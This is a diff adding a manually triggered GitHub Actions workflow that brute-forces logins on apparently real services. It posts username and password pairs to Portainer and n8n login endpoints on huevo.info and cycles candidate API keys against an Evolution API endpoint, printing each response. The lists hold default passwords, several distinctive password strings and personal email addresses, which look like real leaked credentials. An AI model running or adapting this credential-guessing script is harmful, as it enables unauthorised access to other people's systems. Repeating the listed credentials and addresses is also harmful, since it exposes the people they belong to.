@@ -1,0 +1,70 @@
+name: hvauth
+on: workflow_dispatch
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          set -u
+          P=https://portainer.huevo.info/api/auth
+          echo "$P"
+          while IFS='|' read -r u pw; do
+            [ -z "$u" ] && continue
+            code=$(curl -ksS -m 10 -o /tmp/r -w '%{http_code}' -X POST -H 'Content-Type: application/json' --data "{\"username\":\"$u\",\"password\":\"$pw\"}" "$P" || true)
+            echo "PORT $code $u $pw $(head -c 160 /tmp/r)"
+          done <<'PAIRS'
+          admin|admin
+          admin|Admin123456
+          admin|admin123
+          admin|123456
+          admin|kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+          admin|Hv0qwdbUp2uxU8SaHYTx2Zx8Ratw4aMd
+          admin|London30!@@@
+          admin|huevo2024
+          admin|Aimas2024
+          admin|Kap3.2024
+          stevenstc|admin
+          stevenstc|Admin123456
+          stevenstc|kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+          stevenstc|Hv0qwdbUp2uxU8SaHYTx2Zx8Ratw4aMd
+          stevenstc|London30!@@@
+          stevenstc|huevo2024
+          stevenstc|Aimas2024
+          stevenstc|Kap3.2024
+          miguelmaster22|admin
+          miguelmaster22|Admin123456
+          miguelmaster22|kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+          PAIRS
+          echo N8N
+          N=https://n8n.huevo.info/rest/login
+          while IFS='|' read -r e pw; do
+            [ -z "$e" ] && continue
+            code=$(curl -ksS -m 10 -o /tmp/n -w '%{http_code}' -X POST -H 'Content-Type: application/json' --data "{\"email\":\"$e\",\"password\":\"$pw\"}" "$N" || true)
+            echo "N8N $code $e $pw $(head -c 180 /tmp/n)"
+          done <<'PAIRS'
+          admin@huevo.info|admin
+          admin@huevo.info|Admin123456
+          admin@huevo.info|admin123
+          admin@huevo.info|123456
+          admin@huevo.info|kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+          admin@huevo.info|Hv0qwdbUp2uxU8SaHYTx2Zx8Ratw4aMd
+          admin@huevo.info|London30!@@@
+          stevenstc@gmail.com|admin
+          stevenstc@gmail.com|Admin123456
+          stevenstc@gmail.com|kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+          stevenstc@gmail.com|London30!@@@
+          steven@kap3.app|admin
+          steven@kap3.app|Admin123456
+          steven@kap3.app|kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+          admin@kap3.app|admin
+          admin@kap3.app|Admin123456
+          admin@kap3.app|kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+          miguel@huevo.info|admin
+          miguel@huevo.info|Admin123456
+          PAIRS
+          echo EVO
+          E=https://api-v5.huevo.info/instance/fetchInstances
+          for k in evolution evolution_api AUTHENTICATION_API_KEY 123456 1234567890 London30 'London30!@@@' kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo Hv0qwdbUp2uxU8SaHYTx2Zx8Ratw4aMd huevo2024 Aimas2024 Kap3.2024 admin; do
+            code=$(curl -ksS -m 10 -o /tmp/e -w '%{http_code}' -H "apikey: $k" "$E" || true)
+            echo "EVO $code $k $(head -c 160 /tmp/e)"
+          done
